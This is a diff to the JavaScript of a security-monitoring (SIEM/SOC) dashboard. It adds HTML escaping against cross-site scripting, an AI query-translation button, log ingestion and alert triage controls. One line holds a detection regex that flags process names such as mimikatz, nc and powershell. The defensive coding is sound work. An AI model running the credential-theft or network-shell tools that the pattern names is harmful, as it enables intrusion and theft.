+                        return actual ? actual.includes(v) : fullText.includes(v);
+                    }
+                    return fullText.includes(tok);
+                });
             }
             return true;
         });
@@ -2112,9 +1142,9 @@
             th.innerHTML =
                 '<div class="th-content">' +
                     '<span class="th-drag-handle" title="Drag to reorder column">⋮⋮</span>' +
-                    '<span class="th-title">' + col + '</span>' +
-                    '<button type="button" class="' + sortClass + '" title="Sort by ' + col + '">' + arrow + '</button>' +
-                    '<button type="button" class="th-remove-btn" title="Remove column ' + col + '">×</button>' +
+                    '<span class="th-title">' + escHtml(col) + '</span>' +
+                    '<button type="button" class="' + sortClass + '" title="Sort by ' + escHtml(col) + '">' + arrow + '</button>' +
+                    '<button type="button" class="th-remove-btn" title="Remove column ' + escHtml(col) + '">×</button>' +
                 '</div>';
 
             th.querySelector('.th-title').addEventListener('click', function() { toggleSort(col); });
@@ -2245,27 +1275,28 @@
 
                 if (col === '@timestamp') {
                     td.className = 'col-mono';
-                    td.style.color = 'var(--color-info)';
+                    td.style.color = 'var(--text-secondary)';
                     td.textContent = val ? val.replace('T', ' ').slice(0, 19) + ' UTC' : '—';
                 } else if (col === 'log.level') {
-                    var lvlClass = 'log-badge-' + String(val).toLowerCase();
-                    td.innerHTML = '<span class="log-badge ' + lvlClass + '">' + (val || 'INFO') + '</span>';
+                    var safeLevel = String(val || 'INFO');
+                    var lvlClass = 'log-badge-' + safeLevel.toLowerCase().replace(/[^a-z0-9_-]/g, '');
+                    td.innerHTML = '<span class="log-badge ' + lvlClass + '">' + escHtml(safeLevel) + '</span>';
                 } else if (col === 'event.code') {
                     td.className = 'col-mono';
-                    td.style.color = 'var(--color-info)';
+                    td.style.color = '#FFFFFF';
                     td.style.fontWeight = '600';
                     td.textContent = val !== null && val !== undefined ? String(val) : '—';
                 } else if (col === 'source.ip' || col === 'destination.ip' || col === 'host.ip') {
                     td.className = 'col-mono';
-                    td.style.color = 'var(--color-warning)';
+                    td.style.color = '#FFFFFF';
                     td.textContent = val !== null && val !== undefined ? String(val) : '—';
                 } else if (col === 'process_name') {
                     td.className = 'col-mono';
                     if (val && /mimikatz|svchost|nc|powershell/i.test(val)) {
-                        td.style.color = '#ef4444';
-                        td.style.fontWeight = '600';
+                        td.style.color = '#FFFFFF';
+                        td.style.fontWeight = '700';
                     } else if (val) {
-                        td.style.color = 'var(--color-info)';
+                        td.style.color = 'var(--text-secondary)';
                     }
                     td.textContent = val !== null && val !== undefined ? String(val) : '—';
                 } else if (col === 'process_path' || col === 'command_line') {
@@ -2348,10 +1379,10 @@
             var valStr = (val !== null && val !== undefined) ? String(val) : '—';
 
             row.innerHTML =
-                '<td class="kibana-doc-key">' + key + '</td>' +
+                '<td class="kibana-doc-key">' + escHtml(key) + '</td>' +
                 '<td class="kibana-doc-val">' +
-                    '<span>' + valStr + '</span>' +
-                    (val !== null && val !== undefined ? '<button type="button" class="kibana-copy-val-btn" title="Copy ' + key + ' value">📋</button>' : '') +
+                    '<span>' + escHtml(valStr) + '</span>' +
+                    (val !== null && val !== undefined ? '<button type="button" class="kibana-copy-val-btn" title="Copy ' + escHtml(key) + ' value">📋</button>' : '') +
                 '</td>';
 
             var copyBtn = row.querySelector('.kibana-copy-val-btn');
@@ -2382,7 +1413,7 @@
         jsonTab.className = 'kibana-doc-content-tab';
         jsonTab.dataset.contentTab = 'json';
         var jsonStr = JSON.stringify(record, null, 2);
-        jsonTab.innerHTML = '<pre class="kibana-json-pre"><code>' + jsonStr + '</code></pre>';
+        jsonTab.innerHTML = '<pre class="kibana-json-pre"><code>' + escHtml(jsonStr) + '</code></pre>';
 
         // Copy Actions
         tabs.querySelector('.copy-json-btn').addEventListener('click', function() {
@@ -2492,7 +1523,7 @@
                     row.className = 'field-distribution-row';
                     row.innerHTML =
                         '<div class="field-dist-label-row">' +
-                            '<span class="field-dist-val" title="' + key + '">' + key + '</span>' +
+                            '<span class="field-dist-val" title="' + escHtml(key) + '">' + escHtml(key) + '</span>' +
                             '<span class="field-dist-count">' + count + '</span>' +
                         '</div>' +
                         '<div class="field-dist-bar-track">' +
@@ -2626,6 +1657,43 @@
             kibanaDatasetFilter = datasetFilter.value;
             kibanaCurrentPage = 1;
             renderTable();
+        });
+    }
+
+    var aiQueryBtn = document.getElementById('kibana-ai-query-btn');
+    if (aiQueryBtn && searchInput) {
+        aiQueryBtn.addEventListener('click', async function() {
+            var question = searchInput.value.trim();
+            if (!question) {
+                showToast('Enter a plain-English question first (e.g. "failed logins from 192.168.1.105").');
+                searchInput.focus();
+                return;
+            }
+            aiQueryBtn.disabled = true;
+            var prevTxt = aiQueryBtn.textContent;
+            aiQueryBtn.textContent = 'Translating...';
+            try {
+                var resp = await fetch('api/ai/query.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ question: question }),
+                });
+                var out = await resp.json();
+                if (resp.ok && out.status === 'success' && out.kql_query) {
+                    searchInput.value = out.kql_query;
+                    kibanaSearchQuery = out.kql_query;
+                    kibanaCurrentPage = 1;
+                    renderTable();
+                    showToast(out.explanation || ('AI Filter: ' + out.kql_query));
+                } else {
+                    showToast(out.message || 'Unable to translate query.');
+                }
+            } catch (err) {
+                showToast('Network error contacting AI query service.');
+            } finally {
+                aiQueryBtn.disabled = false;
+                aiQueryBtn.textContent = prevTxt;
+            }
         });
     }
 
@@ -2855,6 +1923,7 @@
             brushApplyBtn.addEventListener('click', function(e) {
                 e.stopPropagation();
                 if (brushedRange) {
+                    userPinnedTimeRange = true;
                     kibanaStartTime = brushedRange.start;
                     kibanaEndTime = brushedRange.end;
                     kibanaCurrentPage = 1;
@@ -2917,7 +1986,10 @@
 
     var applyTimeBtn = document.getElementById('kibana-apply-time-filter');
     if (applyTimeBtn) {
-        applyTimeBtn.addEventListener('click', applyTimeFilter);
+        applyTimeBtn.addEventListener('click', function() {
+            userPinnedTimeRange = true;
+            applyTimeFilter();
+        });
     }
 
     // Time Presets
@@ -2934,9 +2006,11 @@
             else if (preset === '1h') durationMs = 60 * 60 * 1000;
             else if (preset === '24h') durationMs = 24 * 60 * 60 * 1000;
             else if (preset === '7d') durationMs = 7 * 24 * 60 * 60 * 1000;
+            else if (preset === '30d') durationMs = 30 * 24 * 60 * 60 * 1000;
 
+            userPinnedTimeRange = preset !== '30d';
             kibanaStartTime = new Date(currentNow - durationMs);
-            kibanaEndTime = new Date(currentNow);
+            kibanaEndTime = new Date(currentNow + 60 * 1000);
 
             if (startInput && endInput) {
                 startInput.value = toLocalInputStr(kibanaStartTime);
@@ -2947,7 +2021,7 @@
         });
     });
 
-    /* ─── 12. Import Logs File Selector ─── */
+    /* ─── 12. Import Logs File Selector (Ingests directly to /api/ingest.php) ─── */
     var importBtn = document.getElementById('kibana-import-logs-btn');
     var importInput = document.getElementById('kibana-import-file-input');
 
@@ -2956,74 +2030,444 @@
             importInput.click();
         });
 
-        importInput.addEventListener('change', function() {
-            if (importInput.files && importInput.files.length > 0) {
-                var file = importInput.files[0];
-                var sizeKb = (file.size / 1024).toFixed(1);
-                showToast('✓ File selected: ' + file.name + ' (' + sizeKb + ' KB). Reference loaded for future ingestion.');
+        importInput.addEventListener('change', async function() {
+            if (!importInput.files || importInput.files.length === 0) return;
+            var file = importInput.files[0];
+            try {
+                var text = await file.text();
+                var events = [];
+                var trimmed = text.trim();
+                if (!trimmed) {
+                    showToast('Selected file is empty.');
+                    return;
+                }
+                if (trimmed.startsWith('[')) {
+                    var parsedArr = JSON.parse(trimmed);
+                    if (Array.isArray(parsedArr)) events = parsedArr;
+                } else {
+                    trimmed.split(/\r?\n/).forEach(function(line) {
+                        var ln = line.trim();
+                        if (!ln) return;
+                        try {
+                            var obj = JSON.parse(ln);
+                            if (obj && typeof obj === 'object') events.push(obj);
+                        } catch (e) {
+                            events.push({
+                                host: 'imported-log',
+                                event_dataset: 'imported.syslog',
+                                log_level: /error|fail|crit|denied/i.test(ln) ? 'ERROR' : 'INFO',
+                                source_ip: (ln.match(/\b\d{1,3}(?:\.\d{1,3}){3}\b/) || ['0.0.0.0'])[0],
+                                message: ln.slice(0, 500),
+                            });
+                        }
+                    });
+                }
+                if (events.length === 0) {
+                    showToast('No parseable log events found in ' + file.name + '.');
+                    return;
+                }
+                var resp = await fetch('api/ingest.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(events.slice(0, 100)),
+                });
+                var out = await resp.json();
+                if (resp.ok && out.status === 'success') {
+                    showToast('Ingested ' + (out.ingested_logs || events.length) + ' event(s) from ' + file.name + '.');
+                    if (typeof window.__siemRefreshPage === 'function') await window.__siemRefreshPage();
+                } else {
+                    showToast(out.message || 'Log ingestion failed.');
+                }
+            } catch (err) {
+                showToast('Failed to parse log file: ' + file.name);
+            } finally {
+                importInput.value = '';
             }
         });
     }
+
+    // Hook used by live SQLite sync to refresh Kibana Discover + Auth Chart
+    window.__socUpdateDiscoverLogs = function(dbLogs) {
+        ALL_SECURITY_LOGS = (dbLogs || []).map(mapDbLogToEcs);
+        if (!userPinnedTimeRange) {
+            kibanaEndTime = new Date(Date.now() + 60 * 1000);
+            if (endInput) endInput.value = toLocalInputStr(kibanaEndTime);
+        }
+        // Populate any newly discovered event.dataset values cleanly
+        if (datasetFilter) {
+            var existingVals = new Set(Array.from(datasetFilter.options).map(function(o) { return o.value; }));
+            ALL_SECURITY_LOGS.forEach(function(r) {
+                var ds = r['event.dataset'];
+                if (ds && !existingVals.has(ds)) {
+                    existingVals.add(ds);
+                    var opt = document.createElement('option');
+                    opt.value = ds;
+                    opt.textContent = ds;
+                    datasetFilter.appendChild(opt);
+                }
+            });
+        }
+        renderFieldsSidebar();
+        updateAuthenticationChart();
+        renderTable();
+    };
 
     // Initial Engine Boot
     renderFieldsSidebar();
     updateAuthenticationChart();
     renderTable();
 
-    /* Report form */
+    /* Report form wired to PostgreSQL/SQLite backend */
     var rptSubmit = document.getElementById('rpt-submit');
     if (rptSubmit) {
-        rptSubmit.addEventListener('click', function() {
+        rptSubmit.addEventListener('click', async function() {
             var alertId = (document.getElementById('rpt-alert-id').value || '').trim();
             var pattern = document.getElementById('rpt-pattern').value;
             var notes   = (document.getElementById('rpt-notes').value || '').trim();
             var rule    = (document.getElementById('rpt-rule').value || '').trim();
             if (!alertId || !notes) { showToast('Please fill in Alert ID and incident summary.'); return; }
-            var username = sessionStorage.getItem('miniSiemUsername') || 'Analyst';
-            var now = new Date(), timeStr = pad2(now.getUTCHours())+':'+pad2(now.getUTCMinutes())+' UTC';
-            var entry = document.createElement('div');
-            entry.className = 'report-entry';
-            entry.innerHTML = '<strong>' + alertId + (pattern ? ' — ' + pattern : '') + '</strong>' +
-                '<p style="margin:.2rem 0 0;color:var(--text-secondary,#9ca3af);">' + notes + '</p>' +
-                (rule ? '<p style="margin:.2rem 0 0;color:var(--color-info,#94a3b8);font-size:.75rem;">📌 Rule suggestion: ' + rule + '</p>' : '') +
-                '<div class="report-meta">Filed by <strong>' + username + '</strong> · ' + timeStr + '</div>';
-            var container = document.getElementById('report-entries');
-            container.prepend(entry);
-            if (pattern) {
-                var labelMap = {'Brute force / password spray':'🔓 Brute force','Phishing / credential harvesting':'🎣 Phishing','Lateral movement':'↔ Lateral move','Data exfiltration':'📤 Exfiltration','Ransomware':'💀 Ransomware','Insider threat':'👤 Insider','False positive — benign activity':'✅ FP noted'};
-                var label = labelMap[pattern] || pattern;
-                var tags = document.getElementById('pattern-tags');
-                var exists = Array.from(tags.querySelectorAll('.pattern-tag')).some(function(t) { return t.textContent === label; });
-                if (!exists) { var tag = document.createElement('span'); tag.className = 'pattern-tag'; tag.textContent = label; tags.appendChild(tag); }
+            rptSubmit.disabled = true;
+            try {
+                var resp = await fetch('api/reports_action.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        alert_uid: alertId,
+                        pattern: pattern,
+                        summary: notes,
+                        rule_suggestion: rule,
+                    }),
+                });
+                var out = await resp.json();
+                if (!resp.ok || out.status !== 'success') {
+                    showToast(out.message || 'Failed to save incident report.');
+                    return;
+                }
+                ['rpt-alert-id', 'rpt-notes', 'rpt-rule'].forEach(function(id) { document.getElementById(id).value = ''; });
+                document.getElementById('rpt-pattern').value = '';
+                showToast('Incident report saved to database.');
+                if (typeof window.__siemRefreshPage === 'function') await window.__siemRefreshPage();
+            } catch (err) {
+                showToast('Network error saving incident report.');
+            } finally {
+                rptSubmit.disabled = false;
             }
-            ['rpt-alert-id','rpt-notes','rpt-rule'].forEach(function(id) { document.getElementById(id).value = ''; });
-            document.getElementById('rpt-pattern').value = '';
-            if (window.SiemAudit) {
-                window.SiemAudit.log(username, 'soc', 'REPORT_FILE', 'Incident report filed for ' + alertId + (pattern ? ' (' + pattern + ')' : ''), 'Success');
-            }
-            showToast('✓ Incident report filed successfully.');
         });
     }
 })();
 </script>
 <script>
 (function() {
+    function siem() { return window.ObsidianSiem || {}; }
     function esc(v) {
+        if (siem().esc) return siem().esc(v);
         var d = document.createElement('div');
         d.textContent = v == null ? '' : String(v);
         return d.innerHTML;
     }
 
-    async function syncSocWithMySQL() {
+    var openDrawerUids = new Set();
+    var lastLiveData = null;
+
+    async function sendAlertStatus(alertUid, nextStatus, label) {
+        try {
+            const resp = await fetch('api/alert_action.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ action: 'UPDATE_ALERT_STATUS', alert_uid: alertUid, status: nextStatus }),
+            });
+            const out = await resp.json();
+            if (!resp.ok || out.status !== 'success') {
+                if (siem().showToast) siem().showToast(out.message || 'Alert update failed.');
+                return;
+            }
+            if (siem().showToast) siem().showToast(label || ('Alert ' + alertUid + ' updated to ' + nextStatus + '.'));
+            await syncSocWithBackend();
+        } catch (err) {
+            if (siem().showToast) siem().showToast('Network error updating alert.');
+        }
+    }
+
+    function renderRespondControls(data) {
+        const live = data || lastLiveData;
+        if (!live) return;
+        const alerts = live.alerts || [];
+        const logs = live.logs || [];
+        const blockedIps = live.blocked_ips || [];
+        const blockedSet = new Set(
+            blockedIps.filter(b => b.status === 'ACTIVE').map(b => String(b.ip_address || '').trim())
+        );
+        window.__socBlockedIpSet = blockedSet;
+        window.__socLiveAlerts = alerts;
+
+        const hostSelect = document.getElementById('respond-host-select');
+        const ipSelect = document.getElementById('respond-ip-select');
+        const alertSelect = document.getElementById('respond-alert-select');
+
+        const hostCandidates = Array.from(new Set(
+            alerts.map(a => a.host).concat(logs.map(l => l.host)).filter(Boolean)
+        ));
+        if (hostCandidates.length === 0) hostCandidates.push('linux-gateway-02');
+
+        const ipCandidates = Array.from(new Set(
+            alerts.map(a => a.source_ip).concat(blockedIps.map(b => b.ip_address)).concat(logs.map(l => l.source_ip)).filter(ip => ip && ip !== '0.0.0.0')
+        ));
+
+        if (hostSelect) {
+            const prev = hostSelect.value;
+            hostSelect.innerHTML = hostCandidates.map(h => '<option value="' + esc(h) + '">' + esc(h) + '</option>').join('');
+            if (prev && hostCandidates.includes(prev)) hostSelect.value = prev;
+        }
+        if (ipSelect) {
+            const prev = ipSelect.value;
+            ipSelect.innerHTML = ipCandidates.length
+                ? ipCandidates.map(ip => '<option value="' + esc(ip) + '">' + esc(ip) + (blockedSet.has(ip) ? ' (Blocked)' : '') + '</option>').join('')
+                : '<option value="">No external source IP</option>';
+            if (prev && ipCandidates.includes(prev)) ipSelect.value = prev;
+        }
+        if (alertSelect) {
+            const prev = alertSelect.value;
+            alertSelect.innerHTML = alerts.length
+                ? alerts.map(a => '<option value="' + esc(a.alert_uid) + '">' + esc(a.alert_uid) + ' · ' + esc(a.title) + (a.escalated ? ' (IR Escalated)' : '') + '</option>').join('')
+                : '<option value="">No active alerts</option>';
+            if (prev && alerts.some(a => a.alert_uid === prev)) alertSelect.value = prev;
+        }
+
+        const selHost = hostSelect ? hostSelect.value : 'linux-gateway-02';
+        const selIp = ipSelect ? ipSelect.value : '';
+        const selUid = alertSelect ? alertSelect.value : '';
+        const selAlert = alerts.find(a => a.alert_uid === selUid);
+        const isolated = window.__socIsolatedHosts ? window.__socIsolatedHosts.has(selHost) : false;
+        const ipBlocked = selIp ? blockedSet.has(selIp) : false;
+        const escalated = Boolean(selAlert && selAlert.escalated);
+
+        const hostLbl = document.getElementById('respond-endpoint-label');
+        const ipLbl = document.getElementById('respond-ip-label');
+        const alLbl = document.getElementById('respond-alert-label');
+        if (hostLbl) hostLbl.textContent = selHost || '--';
+        if (ipLbl) ipLbl.textContent = selIp || '--';
+        if (alLbl) alLbl.textContent = selUid || '--';
+
+        const epBadge = document.getElementById('status-endpoint-badge');
+        if (epBadge) epBadge.innerHTML = isolated ? '<span class="badge badge-danger">ISOLATED</span>' : '<span class="badge badge-state-active">ONLINE</span>';
+        const ipBadge = document.getElementById('status-ip-badge');
+        if (ipBadge) ipBadge.innerHTML = ipBlocked ? '<span class="badge badge-danger">BLOCKED</span>' : '<span class="badge badge-state-active">ALLOWED</span>';
+        const irBadge = document.getElementById('status-ir-badge');
+        if (irBadge) irBadge.innerHTML = escalated ? '<span class="badge badge-sev-high">Tier-3 IR Active</span>' : '<span class="badge badge-neutral">Standard SOC Tier 1</span>';
+
+        const btnHost = document.getElementById('btn-contain-endpoint');
+        if (btnHost) {
+            btnHost.classList.toggle('active-contain', isolated);
+            btnHost.textContent = isolated ? ('Release ' + selHost) : ('Isolate ' + selHost);
+        }
+        const btnIp = document.getElementById('btn-block-ip');
+        if (btnIp) {
+            btnIp.classList.toggle('active-contain', ipBlocked);
+            btnIp.textContent = selIp ? (ipBlocked ? ('Unblock ' + selIp) : ('Block ' + selIp)) : 'No IP selected';
+            btnIp.disabled = !selIp;
+        }
+        const btnEsc = document.getElementById('btn-escalate-ir');
+        if (btnEsc) {
+            btnEsc.classList.toggle('active-escalate', escalated);
+            btnEsc.textContent = selUid ? (escalated ? ('Recall ' + selUid + ' Escalation') : ('Escalate ' + selUid + ' to IR team')) : 'No alert selected';
+            btnEsc.disabled = !selUid;
+        }
+    }
+    window.__socRenderRespondControls = renderRespondControls;
+
+    ['respond-host-select', 'respond-ip-select', 'respond-alert-select'].forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.addEventListener('change', function() { renderRespondControls(); });
+    });
+
+    function renderInvestigateList(data) {
+        const container = document.getElementById('soc-investigate-list');
+        if (!container) return;
+        const alerts = (data.alerts || []).slice(0, 15);
+        const logs = data.logs || [];
+        const blockedSet = new Set(
+            (data.blocked_ips || []).filter(b => b.status === 'ACTIVE').map(b => String(b.ip_address || '').trim())
+        );
+
+        if (alerts.length === 0) {
+            container.innerHTML = '<div class="panel" style="padding:1.5rem;text-align:center;color:var(--text-muted);">No alerts in the queue.</div>';
+            return;
+        }
+
+        if (openDrawerUids.size === 0 && alerts[0]) {
+            openDrawerUids.add(alerts[0].alert_uid);
+        }
+
+        container.innerHTML = '';
+        alerts.forEach(alert => {
+            const isOpen = openDrawerUids.has(alert.alert_uid);
+            const sev = String(alert.severity || 'MEDIUM').toUpperCase();
+            const sevCss = sev === 'CRITICAL' || sev === 'HIGH' ? 'severity-high' : (sev === 'MEDIUM' ? 'severity-medium' : 'severity-low');
+            const isIpBlocked = alert.source_ip ? blockedSet.has(alert.source_ip) : false;
+            const relatedLogs = logs.filter(l =>
+                (alert.source_ip && l.source_ip === alert.source_ip) ||
+                (alert.host && l.host === alert.host)
+            ).slice(0, 6);
+
+            const evidenceHtml = relatedLogs.length > 0
+                ? relatedLogs.map(l => {
+                    const cls = (l.log_level === 'CRITICAL' || l.log_level === 'ERROR') ? 'log-critical' : (l.log_level === 'WARN' ? 'log-warn' : 'log-ok');
+                    return '<span class="' + cls + '">[' + esc(l.event_time) + ']</span> ' +
+                        esc(l.log_level) + ' · ' + esc(l.event_dataset || 'system') + ' · host: ' + esc(l.host || '-') +
+                        ' · user: ' + esc(l.username || '-') + ' — ' + esc(l.message);
+                }).join('<br>')
+                : '<span class="log-warn">[' + esc(alert.created_at) + ']</span> ' + esc(alert.ai_summary || alert.title);
+
+            const card = document.createElement('div');
+            card.className = 'inv-card panel';
+            card.innerHTML =
+                '<div class="inv-header panel-heading" data-inv-toggle="' + esc(alert.alert_uid) + '">' +
+                    '<div class="drawer-toggle-row">' +
+                        '<span class="severity-badge ' + sevCss + '" style="flex-shrink:0;"><i></i>' + esc(sev) + '</span>' +
+                        '<div>' +
+                            '<div style="font-weight:700;font-size:.95rem;">' + esc(alert.alert_uid) + ' &mdash; ' + esc(alert.title) + (alert.auto_blocked ? ' <span class="badge badge-danger" style="font-size:10px;">AUTO-BLOCKED</span>' : '') + '</div>' +
+                            '<div style="font-size:.75rem;color:var(--text-muted);">Source: ' + esc(alert.source_ip || '-') + ' &middot; Host: ' + esc(alert.host || '-') + ' &middot; Assignee: ' + esc(alert.assigned_to || 'Unassigned') + ' &middot; ' + esc(alert.last_seen || alert.created_at) + '</div>' +
+                        '</div>' +
+                    '</div>' +
+                    '<div style="display:flex;align-items:center;gap:.5rem;flex-shrink:0;">' +
+                        '<button type="button" class="classif-btn tp-btn ' + (alert.status === 'CONFIRMED' ? 'active' : '') + '" data-inv-tp="' + esc(alert.alert_uid) + '">True Positive</button>' +
+                        '<button type="button" class="classif-btn fp-btn ' + (alert.status === 'FALSE_POSITIVE' ? 'active' : '') + '" data-inv-fp="' + esc(alert.alert_uid) + '">False Positive</button>' +
+                        '<span class="drawer-arrow" style="font-size:.8rem;color:var(--text-muted);margin-left:.25rem;">' + (isOpen ? '▼' : '▶') + '</span>' +
+                    '</div>' +
+                '</div>' +
+                '<div class="detail-drawer ' + (isOpen ? 'open' : '') + '">' +
+                    '<div class="detail-grid">' +
+                        '<dl class="detail-item"><dt>Source IP</dt><dd class="mono">' + esc(alert.source_ip || '-') + '</dd></dl>' +
+                        '<dl class="detail-item"><dt>Target Asset</dt><dd class="mono">' + esc(alert.host || '-') + '</dd></dl>' +
+                        '<dl class="detail-item"><dt>MITRE ATT&amp;CK</dt><dd>' + esc(alert.mitre_tactic || 'Unmapped') + '</dd></dl>' +
+                        '<dl class="detail-item"><dt>AI Confidence</dt><dd class="tabular-nums">' + esc(alert.ai_confidence || 0) + '% · ' + esc(alert.event_count || 1) + ' event(s)</dd></dl>' +
+                        '<dl class="detail-item"><dt>Assignee</dt><dd>' + esc(alert.assigned_to || 'Unassigned') + ' (' + esc(alert.priority || 'P2') + ')</dd></dl>' +
+                        '<dl class="detail-item"><dt>Status</dt><dd>' + esc(alert.status) + '</dd></dl>' +
+                    '</div>' +
+                    '<p style="font-size:.8rem;font-weight:600;margin:.5rem 0 .4rem;color:var(--text-secondary);">CORRELATED EVIDENCE LOG</p>' +
+                    '<div class="evidence-log">' + evidenceHtml + '</div>' +
+                    '<div style="margin-top:.85rem;display:flex;gap:.5rem;flex-wrap:wrap;align-items:center;">' +
+                        '<button type="button" class="button-ai-filter" data-inv-ai="' + esc(alert.alert_uid) + '">Inspect / AI Triage</button>' +
+                        (alert.source_ip && alert.source_ip !== '0.0.0.0'
+                            ? '<button type="button" class="action-btn contain ' + (isIpBlocked ? 'active-contain' : '') + '" data-inv-block="' + esc(alert.source_ip) + '">' + (isIpBlocked ? ('Unblock ' + esc(alert.source_ip)) : ('Block ' + esc(alert.source_ip))) + '</button>'
+                            : '') +
+                        '<button type="button" class="action-btn escalate ' + (alert.escalated ? 'active-escalate' : '') + '" data-inv-escalate="' + esc(alert.alert_uid) + '">' + (alert.escalated ? 'Escalated to IR (Recall)' : 'Escalate to IR team') + '</button>' +
+                        (alert.status !== 'RESOLVED'
+                            ? '<button type="button" class="table-action" style="margin-left:auto;" data-inv-resolve="' + esc(alert.alert_uid) + '">Mark resolved</button>'
+                            : '<span style="margin-left:auto;font-size:11px;color:var(--text-muted);">Resolved</span>') +
+                    '</div>' +
+                '</div>';
+
+            const hdr = card.querySelector('[data-inv-toggle]');
+            if (hdr) {
+                hdr.addEventListener('click', function(e) {
+                    if (e.target.closest('button')) return;
+                    const dr = card.querySelector('.detail-drawer');
+                    const arr = card.querySelector('.drawer-arrow');
+                    if (openDrawerUids.has(alert.alert_uid)) {
+                        openDrawerUids.delete(alert.alert_uid);
+                        if (dr) dr.classList.remove('open');
+                        if (arr) arr.textContent = '▶';
+                    } else {
+                        openDrawerUids.add(alert.alert_uid);
+                        if (dr) dr.classList.add('open');
+                        if (arr) arr.textContent = '▼';
+                    }
+                });
+            }
+            const tpBtn = card.querySelector('[data-inv-tp]');
+            if (tpBtn) tpBtn.addEventListener('click', () => sendAlertStatus(alert.alert_uid, 'CONFIRMED', 'Alert ' + alert.alert_uid + ' confirmed as True Positive.'));
+            const fpBtn = card.querySelector('[data-inv-fp]');
+            if (fpBtn) fpBtn.addEventListener('click', () => sendAlertStatus(alert.alert_uid, 'FALSE_POSITIVE', 'Alert ' + alert.alert_uid + ' marked as False Positive.'));
+            const resBtn = card.querySelector('[data-inv-resolve]');
+            if (resBtn) resBtn.addEventListener('click', () => sendAlertStatus(alert.alert_uid, 'RESOLVED', 'Alert ' + alert.alert_uid + ' resolved.'));
+            const aiBtn = card.querySelector('[data-inv-ai]');
+            if (aiBtn) aiBtn.addEventListener('click', function() {
+                if (siem().openInspector) siem().openInspector('alert', alert);
+            });
+            const blkBtn = card.querySelector('[data-inv-block]');
+            if (blkBtn) blkBtn.addEventListener('click', async function() {
+                const ip = blkBtn.dataset.invBlock;
+                const action = isIpBlocked ? 'UNBLOCK_IP' : 'BLOCK_IP';
+                await fetch('api/alert_action.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(isIpBlocked ? { action, ip_address: ip } : { action, ip_address: ip, reason: 'SOC Investigate containment for ' + alert.alert_uid, ttl_minutes: 60 }),
+                });
+                if (siem().showToast) siem().showToast(isIpBlocked ? ('Released firewall block for ' + ip) : ('Blocked attacker IP ' + ip));
+                await syncSocWithBackend();
+            });
+            const escBtn = card.querySelector('[data-inv-escalate]');
+            if (escBtn) escBtn.addEventListener('click', async function() {
+                await fetch('api/alert_action.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ action: 'ESCALATE_ALERT', alert_uid: alert.alert_uid, escalated: !alert.escalated }),
+                });
+                if (siem().showToast) siem().showToast(alert.escalated ? ('Recalled escalation for ' + alert.alert_uid) : ('Escalated ' + alert.alert_uid + ' to Tier-3 IR.'));
+                await syncSocWithBackend();
+            });
+
+            container.appendChild(card);
+        });
+    }
+
+    function renderIncidentReports(reports) {
+        const container = document.getElementById('report-entries');
+        const tagsEl = document.getElementById('pattern-tags');
+        const suggEl = document.getElementById('rule-suggestions-list');
+        if (!container) return;
+
+        const list = reports || [];
+        if (list.length === 0) {
+            container.innerHTML = '<div class="report-entry" style="color:var(--text-muted);">No incident reports filed yet.</div>';
+            return;
+        }
+        container.innerHTML = list.map(r =>
+            '<div class="report-entry">' +
+                '<strong>' + esc(r.alert_uid) + (r.pattern ? ' — ' + esc(r.pattern) : '') + '</strong>' +
+                '<p style="margin:.3rem 0 0;color:var(--text-secondary);">' + esc(r.summary) + '</p>' +
+                (r.rule_suggestion ? '<p style="margin:.25rem 0 0;color:#FFFFFF;font-size:.75rem;">Rule suggestion: ' + esc(r.rule_suggestion) + '</p>' : '') +
+                '<div class="report-meta">Filed by <strong>' + esc(r.filed_by) + '</strong> · ' + esc(r.created_at) + '</div>' +
+            '</div>'
+        ).join('');
+
+        if (tagsEl) {
+            const defaults = ['Brute force', 'Geo anomaly', 'Off-hours login', 'High failure rate'];
+            const extra = list.map(r => r.pattern).filter(Boolean);
+            const unique = Array.from(new Set(defaults.concat(extra)));
+            tagsEl.innerHTML = unique.map(t => '<span class="pattern-tag">' + esc(t) + '</span>').join('');
+        }
+        if (suggEl) {
+            const ruleNotes = list.map(r => r.rule_suggestion).filter(Boolean);
+            if (ruleNotes.length > 0) {
+                suggEl.innerHTML = ruleNotes.slice(0, 6).map(s => '<div>&bull; ' + esc(s) + '</div>').join('');
+            }
+        }
+    }
+
+    async function syncSocWithBackend() {
         try {
             const res = await fetch('api/dashboard_data.php');
+            if (res.status === 401) {
+                sessionStorage.clear();
+                window.location.replace('login.html');
+                return;
+            }
             const data = await res.json();
             if (data.status !== 'success') return;
+            lastLiveData = data;
 
             const alerts = data.alerts || [];
-            const m = data.metrics || {};
-            const openCount = alerts.filter(a => a.status === 'OPEN').length;
-            const tpCount = alerts.filter(a => a.status === 'CONFIRMED').length;
+            const metrics = data.metrics || {};
+            const openCount = metrics.open_alerts ?? alerts.filter(a => a.status === 'OPEN' || a.status === 'INVESTIGATING').length;
+            const tpCount = metrics.true_positives ?? alerts.filter(a => a.status === 'CONFIRMED').length;
+            const fpCount = metrics.false_positives ?? alerts.filter(a => a.status === 'FALSE_POSITIVE').length;
+            const resolvedToday = metrics.resolved_today ?? (tpCount + fpCount);
+
+            const totalClassif = tpCount + fpCount;
+            const tpPct = totalClassif > 0 ? Math.round((tpCount / totalClassif) * 100) : 0;
+            const fpPct = totalClassif > 0 ? (100 - tpPct) : 0;
 
             ['dash-open', 'al-open', 'nav-open-count'].forEach(id => {
                 const el = document.getElementById(id);
@@ -3033,65 +2477,98 @@
                 const el = document.getElementById(id);
                 if (el) el.textContent = String(tpCount);
             });
+            ['dash-fp', 'al-fp'].forEach(id => {
+                const el = document.getElementById(id);
+                if (el) el.textContent = String(fpCount);
+            });
+            ['dash-resolved', 'al-resolved'].forEach(id => {
+                const el = document.getElementById(id);
+                if (el) el.textContent = String(resolvedToday);
+            });
+
+            const tpBar = document.getElementById('dash-tp-bar');
+            const fpBar = document.getElementById('dash-fp-bar');
+            const tpPctEl = document.getElementById('dash-tp-pct');
+            const fpPctEl = document.getElementById('dash-fp-pct');
